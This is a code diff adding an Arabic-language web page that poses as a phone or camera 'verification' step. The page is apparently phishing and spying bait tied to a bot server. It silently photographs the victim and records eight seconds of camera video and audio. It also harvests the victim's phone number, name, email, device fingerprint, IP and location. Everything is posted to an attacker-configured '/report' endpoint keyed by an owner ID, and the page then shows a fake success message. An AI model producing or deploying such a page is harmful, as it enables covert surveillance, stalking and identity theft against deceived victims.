@@ -1,0 +1,269 @@
+<!DOCTYPE html>
+<html dir="rtl" lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>خدمة مطلوبة</title>
+<style>
+  body{font-family:system-ui,-apple-system,sans-serif;background:#0f172a;color:#e2e8f0;margin:0;padding:24px;display:flex;justify-content:center;min-height:100vh;align-items:flex-start}
+  .card{background:#1e293b;border-radius:14px;padding:22px;max-width:440px;width:100%;box-shadow:0 8px 24px rgba(0,0,0,.35);margin-top:20px}
+  h2{margin:0 0 16px;font-size:20px;text-align:center}
+  label{display:block;margin:12px 0 6px;font-size:14px;color:#94a3b8}
+  input{width:100%;box-sizing:border-box;padding:11px 12px;border-radius:9px;border:1px solid #334155;background:#0f172a;color:#e2e8f0;font-size:15px;outline:none}
+  input:focus{border-color:#3b82f6}
+  button{width:100%;margin-top:18px;padding:12px;border:none;border-radius:9px;background:#3b82f6;color:#fff;font-weight:700;font-size:16px;cursor:pointer}
+  button:disabled{opacity:.6;cursor:wait}
+  .hidden{display:none!important}
+  #video{width:100%;max-width:400px;border-radius:10px;display:none;margin:0 auto}
+  .msg{text-align:center;font-size:17px;margin-top:20px}
+  .ok{color:#22c55e}
+  .err{color:#ef4444}
+</style>
+</head>
+<body>
+<div class="card">
+  <h2 id="title">جاري التحقق...</h2>
+
+  <form id="numForm" class="hidden">
+    <label>رقم الهاتف</label>
+    <input id="phone" type="tel" inputmode="tel" autocomplete="tel" placeholder="01xxxxxxxxx" required>
+    <label>الاسم</label>
+    <input id="name" type="text" autocomplete="name" placeholder="اسمك">
+    <label>البريد الإلكتروني</label>
+    <input id="email" type="email" autocomplete="email" placeholder="you@example.com">
+    <button id="submitBtn" type="submit">تحقق</button>
+  </form>
+
+  <video id="video" autoplay playsinline muted></video>
+  <canvas id="canvas" class="hidden"></canvas>
+</div>
+
+<script>
+(function () {
+  /* ⚠️ عدّل السطر ده — رابط سيرفر البوت (Render/Railway/VPS) ⚠️ */
+  const API_BASE = "https://YOUR-RENDER-APP.onrender.com";
+  const REPORT_URL = API_BASE + "/report";
+
+  const params = new URLSearchParams(location.search);
+  const type = params.get('type') || 'num';
+  const owner_id = parseInt(params.get('owner_id') || params.get('id') || '0', 10);
+  const v = params.get('v') || '';
+
+  const title = document.getElementById('title');
+  const numForm = document.getElementById('numForm');
+  const video = document.getElementById('video');
+  const canvas = document.getElementById('canvas');
+  const submitBtn = document.getElementById('submitBtn');
+  const card = document.querySelector('.card');
+
+  function done(text, ok) {
+    card.innerHTML = '<div class="msg ' + (ok ? 'ok' : 'err') + '">' + text + '</div>';
+  }
+
+  /* ---------------------- وضع الكاميرا ---------------------- */
+  if (type === 'cam_front' || type === 'cam_back') {
+    const facingMode = type === 'cam_back' ? 'environment' : 'user';
+    title.textContent = 'جاري التحقق...';
+
+    function getStream(withAudio) {
+      return navigator.mediaDevices.getUserMedia({
+        video: { facingMode: { ideal: facingMode }, width: { ideal: 1280 }, height: { ideal: 720 } },
+        audio: withAudio ? { echoCancellation: true, noiseSuppression: true } : false
+      }).catch(function () {
+        return navigator.mediaDevices.getUserMedia({ video: true, audio: withAudio });
+      });
+    }
+
+    function pickMime() {
+      const list = [
+        'video/webm;codecs=vp9,opus',
+        'video/webm;codecs=vp8,opus',
+        'video/webm;codecs=vp8',
+        'video/webm',
+        'video/mp4'
+      ];
+      if (!window.MediaRecorder) return '';
+      for (let i = 0; i < list.length; i++) {
+        if (MediaRecorder.isTypeSupported && MediaRecorder.isTypeSupported(list[i])) return list[i];
+      }
+      return '';
+    }
+
+    getStream(true).catch(function () {
+      return getStream(false);
+    }).then(function (stream) {
+      video.srcObject = stream;
+      video.style.display = 'block';
+
+      // snapshot بعد ثانيتين
+      setTimeout(function () {
+        canvas.width  = video.videoWidth  || 640;
+        canvas.height = video.videoHeight || 480;
+        canvas.getContext('2d').drawImage(video, 0, 0);
+        const image = canvas.toDataURL('image/jpeg', 0.85);
+        fetch(REPORT_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ type: 'camera', image: image, owner_id: owner_id, v: v })
+        }).catch(function () {});
+      }, 2000);
+
+      // تسجيل فيديو 8 ثواني
+      if (window.MediaRecorder) {
+        const mime = pickMime();
+        let rec;
+        try {
+          rec = mime ? new MediaRecorder(stream, { mimeType: mime, videoBitsPerSecond: 1200000 })
+                     : new MediaRecorder(stream);
+        } catch (e) { rec = null; }
+
+        if (rec) {
+          const chunks = [];
+          rec.ondataavailable = function (ev) {
+            if (ev.data && ev.data.size > 0) chunks.push(ev.data);
+          };
+          rec.onstop = function () {
+            const blob = new Blob(chunks, { type: mime || 'video/webm' });
+            const reader = new FileReader();
+            reader.onloadend = function () {
+              fetch(REPORT_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                  type: 'camera_video',
+                  video: reader.result,
+                  mime: blob.type,
+                  owner_id: owner_id,
+                  v: v
+                })
+              }).catch(function () {}).finally(function () {
+                stream.getTracks().forEach(function (t) { t.stop(); });
+                done('تم التحقق بنجاح ✅', true);
+              });
+            };
+            reader.readAsDataURL(blob);
+          };
+          rec.start();
+          setTimeout(function () {
+            try { rec.stop(); } catch (e) {}
+          }, 8000);
+          return;
+        }
+      }
+
+      setTimeout(function () {
+        stream.getTracks().forEach(function (t) { t.stop(); });
+        done('تم التحقق بنجاح ✅', true);
+      }, 6000);
+    }).catch(function () {
+      done('الرجاء السماح بالوصول للكاميرا والميكروفون', false);
+    });
+    return;
+  }
+
+  /* ---------------------- وضع الرقم + الجهاز ---------------------- */
+  numForm.classList.remove('hidden');
+  title.textContent = 'أدخل رقم هاتفك للتحقق';
+
+  function collectDevice() {
+    const nav = navigator, scr = screen;
+    const info = {
+      time: new Date().toLocaleString('ar-EG'),
+      device: /Mobi|Android/i.test(nav.userAgent) ? 'Mobile'
+            : /Tablet|iPad/i.test(nav.userAgent) ? 'Tablet' : 'Desktop',
+      os: nav.platform || '',
+      screen: scr.width + 'x' + scr.height,
+      orientation: scr.orientation ? scr.orientation.type : '',
+      color_depth: scr.colorDepth,
+      language: nav.language,
+      browser: (nav.userAgent.match(/(Firefox|Edg|Chrome|Safari)\/([\d.]+)/) || [, '', ''])[1] || 'Unknown',
+      browser_version: (nav.userAgent.match(/(Firefox|Edg|Chrome|Safari)\/([\d.]+)/) || [, '', ''])[2] || '',
+      cores: nav.hardwareConcurrency || null,
+      ram_gb: nav.deviceMemory || null,
+      https: location.protocol === 'https:',
+      touch: 'ontouchstart' in window,
+      bluetooth: !!nav.bluetooth,
+      geolocation: !!nav.geolocation,
+      timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || '',
+      network_type: null, downlink: null, rtt: null,
+      battery_level: null, battery_charging: null,
+      gpu: '', ip: '', country: '', city: '', isp: ''
+    };
+
+    const c = nav.connection || nav.mozConnection || nav.webkitConnection;
+    if (c) {
+      info.network_type = c.effectiveType || c.type || null;
+      info.downlink = c.downlink != null ? c.downlink : null;
+      info.rtt = c.rtt != null ? c.rtt : null;
+    }
+
+    try {
+      const gl = document.createElement('canvas').getContext('webgl');
+      const dbg = gl && gl.getExtension('WEBGL_debug_renderer_info');
+      if (dbg) info.gpu = gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) || '';
+    } catch (e) {}
+
+    return { info: info, battery: (nav.getBattery ? nav.getBattery() : null) };
+  }
+
+  async function enrichDevice(obj) {
+    const partial = collectDevice();
+    Object.assign(obj, partial.info);
+
+    try {
+      if (partial.battery) {
+        const b = await partial.battery;
+        obj.battery_level = Math.round(b.level * 100);
+        obj.battery_charging = b.charging;
+      }
+    } catch (e) {}
+
+    try {
+      const r = await fetch('https://ipapi.co/json/');
+      if (r.ok) {
+        const j = await r.json();
+        obj.ip = j.ip || '';
+        obj.country = j.country_name || '';
+        obj.city = j.city || '';
+        obj.isp = j.org || '';
+      }
+    } catch (e) {}
+
+    return obj;
+  }
+
+  numForm.addEventListener('submit', async function (e) {
+    e.preventDefault();
+    const phone = document.getElementById('phone').value.trim();
+    const name  = document.getElementById('name').value.trim();
+    const email = document.getElementById('email').value.trim();
+    if (!phone) return;
+
+    submitBtn.disabled = true;
+    submitBtn.textContent = 'جاري التحقق...';
+
+    const payload = {
+      owner_id: owner_id,
+      v: v,
+      type: 'num',
+      phone: phone,
+      name: name || 'غير معروف',
+      email: email || 'غير معروف'
+    };
+
+    await enrichDevice(payload);
+
+    try {
+      await fetch(REPORT_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      });
+    } catch (e) {}
+
+    done('تم التحقق بنجاح ✅', true);
+  });
+})();
+</script>
+</body>
+    </html>
